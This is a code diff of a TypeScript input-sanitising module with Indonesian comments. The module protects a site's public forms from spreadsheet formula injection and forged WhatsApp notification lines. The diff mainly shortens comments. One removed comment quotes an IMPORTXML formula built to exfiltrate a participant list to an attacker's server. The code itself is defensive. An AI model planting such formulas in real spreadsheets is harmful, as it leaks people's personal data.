@@ -1,40 +1,19 @@
 /**
- * Pembersihan nilai yang datang dari formulir publik (lead & pendaftaran
- * bootcamp), sebelum dipakai di dua tujuan yang sama-sama membaca teks sebagai
- * perintah, bukan sebagai data.
- *
- * Dikumpulkan di satu berkas tanpa impor Next supaya bisa diuji langsung, dan
- * supaya route berikutnya yang menulis ke Sheet tidak perlu mengingat ulang
- * aturan yang sama.
+ * Pembersihan nilai dari formulir publik sebelum masuk Google Sheets dan pesan WhatsApp
+ * panitia, dua tujuan yang bisa membaca teks sebagai perintah. Tanpa impor Next supaya bisa
+ * diuji langsung.
  */
 
-/**
- * Panjang wajar untuk satu isian form. Bukan aturan bisnis, cuma pagar: tanpa
- * ini satu kiriman berisi ratusan ribu karakter mendarat utuh di spreadsheet
- * dan di pesan WhatsApp panitia, dan tidak ada isian sah yang sepanjang itu.
- */
+/** Pagar panjang satu isian, supaya kiriman raksasa tidak mendarat utuh di Sheet dan WhatsApp. */
 export const DEFAULT_MAX_LENGTH = 120;
 
 /** Alamat email sah bisa panjang; 254 adalah batas dari RFC 5321. */
 export const EMAIL_MAX_LENGTH = 254;
 
 /**
- * Bentuk alamat email yang diterima setiap formulir di app ini.
- *
- * Dikumpulkan di sini karena sebelumnya ditulis ulang di EMPAT tempat dengan
- * dua pola yang berbeda: checkout, tombol beli, formulir konsultasi STS, dan
- * penukaran hadiah bootcamp. Bedanya halus dan justru itu masalahnya, karena
- * dua di antaranya adalah sisi klien dan sisi server dari satu formulir yang
- * sama: pola yang lebih longgar di server berarti tombol belinya menolak
- * alamat yang sebenarnya diterima, atau sebaliknya.
- *
- * Yang dipakai adalah pola paling ketat dari keempatnya, yang meminta ekor
- * domain minimal dua huruf. Tidak ada TLD satu huruf, jadi tidak ada alamat
- * sah yang hilang karenanya.
- *
- * Sengaja tidak mencoba menegakkan RFC 5322: validasi email yang benar-benar
- * lengkap tidak mungkin lewat regex, dan yang menentukan alamatnya sungguhan
- * atau bukan tetap email yang dikirim ke sana.
+ * Bentuk email yang diterima setiap formulir, di satu tempat supaya sisi klien dan server satu
+ * formulir tidak bisa berselisih. Ekor domain minimal dua huruf (tidak ada TLD satu huruf).
+ * Sengaja tidak mencoba RFC 5322: alamatnya sungguhan atau bukan terbukti saat dikirimi email.
  */
 export const EMAIL_PATTERN = /^[^\s@]+@[^\s@]+\.[^\s@]{2,}$/;
 
@@ -53,12 +32,8 @@ export function readField(value: unknown, maxLength: number = DEFAULT_MAX_LENGTH
 }
 
 /**
- * Nama isian jebakan di formulir publik.
- *
- * Isiannya disembunyikan dari manusia (di luar layar, tanpa tab, tanpa
- * autocomplete), jadi yang mengisinya hampir pasti bot yang mengisi setiap
- * input yang ditemuinya. Namanya sengaja terdengar wajar supaya bot tidak
- * melewatinya.
+ * Isian jebakan, tersembunyi dari manusia; yang mengisinya hampir pasti bot. Namanya sengaja
+ * terdengar wajar supaya bot tidak melewatinya.
  */
 export const ISIAN_JEBAKAN = 'situs';
 
@@ -75,22 +50,13 @@ export function kenaJebakan(body: Record<string, unknown>): boolean {
 const FORMULA_STARTERS = new Set(['=', '+', '-', '@']);
 
 /**
- * Nilai yang aman ditulis ke Google Sheets lewat webhook Apps Script.
+ * Nilai yang aman ditulis ke Google Sheets lewat webhook Apps Script. appendRow() mengurai sel
+ * yang diawali "=", "+", "-", atau "@" sebagai rumus, sehingga pengisi form bisa menanam
+ * `=IMPORTXML(...)` yang mengirim seluruh daftar peserta ke server-nya saat sheet dibuka.
  *
- * `appendRow()` dan `setValues()` mengurai sel persis seperti orang yang
- * mengetiknya: sel yang diawali "=", "+", "-", atau "@" jadi rumus. Artinya
- * pengisi form publik bisa menanam `=IMPORTXML("https://.../?d="&JOIN(",",A1:Z200))`
- * di kolom nama, dan seluruh daftar peserta terkirim ke server dia begitu
- * panitia membuka sheet-nya.
- *
- * Tanda kutip tunggal di depan adalah penanda "paksa jadi teks" milik Sheets
- * sendiri, jadi selnya tetap terbaca sama oleh manusia tapi tidak pernah
- * dieksekusi. Membuang karakternya ditolak sebagai alternatif: nomor WhatsApp
- * yang sah memang diawali "+", dan menghapusnya diam-diam merusak data yang
- * benar demi menahan yang jahat.
- *
- * Jalur Sheets API di bootcampSheet.ts tidak butuh ini: seluruh penulisannya
- * memakai `valueInputOption: 'RAW'`, yang memang tidak mengurai rumus.
+ * Diberi tanda kutip tunggal (penanda "paksa teks" milik Sheets), bukan dibuang karakternya:
+ * nomor WhatsApp sah diawali "+". Jalur Sheets API di bootcampSheet.ts tidak butuh ini karena
+ * memakai `valueInputOption: 'RAW'`.
  */
 export function sheetSafe(value: string): string {
   if (!value) return value;
@@ -107,29 +73,18 @@ export function sheetSafePayload<T extends Record<string, unknown>>(payload: T):
 }
 
 /**
- * Nilai yang aman ditempel ke notifikasi WhatsApp panitia.
- *
- * Notifikasinya berbentuk blok berbaris tetap ("Nama: ...", "WhatsApp: ...")
- * yang dibaca tim sebagai kabar resmi dari sistem. Satu baris baru di dalam
- * isian sudah cukup untuk memalsukan blok kedua, lengkap dengan nomor
- * WhatsApp pengirimnya sendiri, supaya tim menghubungi nomor itu.
- *
- * Yang dinetralkan hanya baris barunya, bukan tanda bintang penebal WhatsApp:
- * nama usaha yang memakai "*" itu ada, dan teks tebal dalam satu baris tidak
- * bisa menyusun blok palsu yang meyakinkan.
+ * Nilai yang aman ditempel ke notifikasi WhatsApp panitia. Notifikasinya blok berbaris tetap
+ * ("Nama: ...", "WhatsApp: ..."), dan satu baris baru di isian cukup untuk memalsukan blok kedua
+ * dengan nomor pengirim sendiri. Tanda bintang dibiarkan: nama usaha ada yang memakainya.
  */
 export function oneLine(value: string): string {
   return value.replace(/\s+/g, ' ').trim();
 }
 
 /**
- * Apakah nomor telepon internasional (kode negara ikut) punya jumlah digit yang
- * masuk akal: 8 sampai 15, batas atas dari E.164.
- *
- * Longgar dengan sengaja, karena form konsultasi menerima nomor dari negara mana
- * pun dan aturan panjang per negara tidak sepadan dirawat di sini. Yang ditahan
- * cuma isian yang jelas tidak bisa dihubungi, seperti "123", yang dulu diterima
- * server dan mendarat di sheet sebagai lead tanpa jalan untuk dihubungi.
+ * Apakah nomor internasional (dengan kode negara) punya 8-15 digit (batas E.164). Sengaja
+ * longgar karena nomor dari negara mana pun diterima; yang ditahan cuma isian yang jelas tidak
+ * bisa dihubungi seperti "123".
  */
 export function nomorTeleponWajar(raw: string): boolean {
   const digits = raw.replace(/\D/g, '');
